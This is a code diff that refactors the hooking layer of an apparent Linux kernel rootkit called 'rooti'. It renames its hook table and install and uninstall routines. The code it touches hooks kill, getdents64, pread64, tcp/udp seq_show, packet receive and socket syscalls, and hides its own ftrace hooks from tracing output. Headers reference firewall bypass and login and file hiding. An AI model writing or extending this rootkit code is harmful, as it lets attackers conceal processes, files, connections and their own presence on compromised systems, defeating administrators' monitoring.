@@ -17,7 +17,7 @@
 #include "capabilities/fw_bypass.h"
 #include "capabilities/hiding/dentry.h"
 #include "capabilities/hiding/login.h"
-#include "hooking.h"
+#include "hook.h"
 #include "state.h"
 #include "utils.h"
 #include "config.h"
@@ -413,7 +413,6 @@ static int hook_ftrace_seq_show(struct seq_file *m, void *v)
 
     struct ftrace_iterator *iter = m->private;
     struct dyn_ftrace *rec = iter->func;
-    struct rooti_func_hook *hook;
 
     if (!rec)
         return orig_ftrace_seq_show(m, v);
@@ -421,11 +420,9 @@ static int hook_ftrace_seq_show(struct seq_file *m, void *v)
     if (within_module(rec->ip, THIS_MODULE))
         return 0;
 
-    list_for_each_entry(hook, &rooti_active_hooks, list) {
-        if (iter->flags & (FTRACE_ITER_ENABLED | FTRACE_ITER_TOUCHED) && rec->ip == hook->addr) {
+    if (iter->flags & (FTRACE_ITER_ENABLED | FTRACE_ITER_TOUCHED) &&
+        rooti_hook_exists_for_addr(rec->ip))
             return 0;
-        }
-    }
 
     if (iter->flags & FTRACE_ITER_TOUCHED &&
         rec->ip == (unsigned long)rooti_syms.kallsyms_lookup_name) {
@@ -436,22 +433,22 @@ static int hook_ftrace_seq_show(struct seq_file *m, void *v)
 }
 #endif
 
-struct rooti_func_hook rooti_func_hooks[] = {
-    ROOTI_FUNC_HOOK(ROOTI_SYSCALL_NAME("sys_kill"), hook_kill, &orig_kill),
-    ROOTI_FUNC_HOOK(ROOTI_SYSCALL_NAME("sys_pread64"), hook_pread64, &orig_pread64),
-    ROOTI_FUNC_HOOK(ROOTI_SYSCALL_NAME("sys_getdents64"), hook_getdents64, &orig_getdents64),
-    ROOTI_FUNC_HOOK("tcp4_seq_show", hook_tcp4_seq_show, &orig_tcp4_seq_show),
-    ROOTI_FUNC_HOOK("udp4_seq_show", hook_udp4_seq_show, &orig_udp4_seq_show),
+struct rooti_hook rooti_hooks[] = {
+    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_kill"), hook_kill, &orig_kill),
+    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_pread64"), hook_pread64, &orig_pread64),
+    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_getdents64"), hook_getdents64, &orig_getdents64),
+    ROOTI_HOOK("tcp4_seq_show", hook_tcp4_seq_show, &orig_tcp4_seq_show),
+    ROOTI_HOOK("udp4_seq_show", hook_udp4_seq_show, &orig_udp4_seq_show),
 #ifndef ROOTI_PCAP_FILTER_METHOD_PROG
-    ROOTI_FUNC_HOOK("packet_rcv", hook_packet_rcv, &orig_packet_rcv),
-    ROOTI_FUNC_HOOK("tpacket_rcv", hook_tpacket_rcv, &orig_tpacket_rcv),
+    ROOTI_HOOK("packet_rcv", hook_packet_rcv, &orig_packet_rcv),
+    ROOTI_HOOK("tpacket_rcv", hook_tpacket_rcv, &orig_tpacket_rcv),
 #else
-    ROOTI_FUNC_HOOK(ROOTI_SYSCALL_NAME("sys_socket"), hook_socket, &orig_socket),
-    ROOTI_FUNC_HOOK(ROOTI_SYSCALL_NAME("sys_setsockopt"), hook_setsockopt, &orig_setsockopt),
+    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_socket"), hook_socket, &orig_socket),
+    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_setsockopt"), hook_setsockopt, &orig_setsockopt),
 #endif
-    ROOTI_FUNC_HOOK("do_exit", hook_do_exit, &orig_do_exit),
-    ROOTI_FUNC_HOOK("random_read_iter", hook_random_read_iter, &orig_random_read_iter),
-    ROOTI_FUNC_HOOK("urandom_read_iter", hook_random_read_iter, &orig_urandom_read_iter)
+    ROOTI_HOOK("do_exit", hook_do_exit, &orig_do_exit),
+    ROOTI_HOOK("random_read_iter", hook_random_read_iter, &orig_random_read_iter),
+    ROOTI_HOOK("urandom_read_iter", hook_random_read_iter, &orig_urandom_read_iter)
 };
 
 static int __init rooti_init(void)
@@ -479,9 +476,9 @@ static int __init rooti_init(void)
         return err;
     }
 
-    err = rooti_install_func_hooks(rooti_func_hooks, ARRAY_SIZE(rooti_func_hooks));
+    err = rooti_hooks_install(rooti_hooks, ARRAY_SIZE(rooti_hooks));
     if (err) {
-        ROOTI_DEBUG("rooti_install_func_hooks() failed: %d", err);
+        ROOTI_DEBUG("rooti_hooks_install() failed: %d", err);
         goto error_install_func_hooks;
     }
 
@@ -508,7 +505,7 @@ static int __init rooti_init(void)
     return 0;
 
 error_install_fw_hooks:
-    rooti_uninstall_func_hooks(rooti_func_hooks, ARRAY_SIZE(rooti_func_hooks));
+    rooti_hooks_uninstall(rooti_hooks, ARRAY_SIZE(rooti_hooks));
 error_install_func_hooks:
     return err;
 }
@@ -522,7 +519,7 @@ static void __exit rooti_exit(void)
     rooti_memory_protect();
 #endif
 
-    rooti_uninstall_func_hooks(rooti_func_hooks, ARRAY_SIZE(rooti_func_hooks));
+    rooti_hooks_uninstall(rooti_hooks, ARRAY_SIZE(rooti_hooks));
     rooti_uninstall_fw_bypass_hooks();
 
     // Release any remaining records
